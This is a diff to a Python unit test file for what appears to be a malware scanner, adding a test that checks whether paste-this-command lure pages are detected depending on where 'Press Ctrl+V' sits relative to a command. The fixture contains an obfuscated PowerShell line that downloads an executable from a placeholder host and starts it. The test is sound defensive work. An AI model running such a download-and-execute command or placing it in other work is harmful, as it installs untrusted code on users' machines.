@@ -9,6 +9,7 @@ import unittest
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 import engine as E
+import webcode
 
 PACKED = ((18, 'packed/encrypted with UPX to hide its code'), (12, 'has code sections that can rewrite themselves (UPX0, UPX1)'),
           (12, 'its code is compressed or encrypted (high entropy in UPX1)'), (15, 'imports almost nothing and hides its real code - typical of packed malware'))
@@ -80,6 +81,24 @@ class LargerSample(unittest.TestCase):
                     [(18, 'contains commands to do something'), (8, 'not every file inside this program was checked (too many)')])
         E.apply_signature(r, 'NotSigned', '')
         self.assertEqual(E.finalize(r)['level'], 'low')
+
+    def test_a_manual_on_one_page_names_the_keys_to_paste_with_somewhere(self):
+        """Python's list of changes: 2.2 million letters, in which commands and Ctrl+V are chapters apart. It was Medium."""
+        act = '<pre>' + P('i~~wr https://example.com/tool.ex~~e -OutFile tool.ex~~e; Start-Pro~~cess tool.ex~~e') + '</pre>'
+        keys, filler = '<p>Press Ctrl+V to paste.</p>', '<p>' + 'An ordinary sentence of a manual. ' * 2000 + '</p>'
+
+        def told(*parts):
+            page = ('<!doctype html><html><body>' + ''.join(parts) + '</body></html>').lower()
+            r = E.new_result('C:\\x\\changelog.html')
+            r['name'] = 'changelog.html'
+            E.analyze_script_text(r, page)
+            self.assertTrue(r['reasons'])                                   # (the general rules do see the command)
+            webcode.only_shown(r, page)
+            return bool(r['reasons'])
+        self.assertFalse(told(act, filler, keys))
+        self.assertTrue(told(act, keys, filler))                            # the keys beside the command: a lure, however much comes after it
+        self.assertTrue(told(filler, act, '<p>Then:</p>', keys))
+        self.assertTrue(told(act, '<p>' + 'A short page. ' * 900 + '</p>', keys))      # on a page of ordinary length the keys are enough
 
     HIDDEN = 'runs hidden or encoded commands'
 
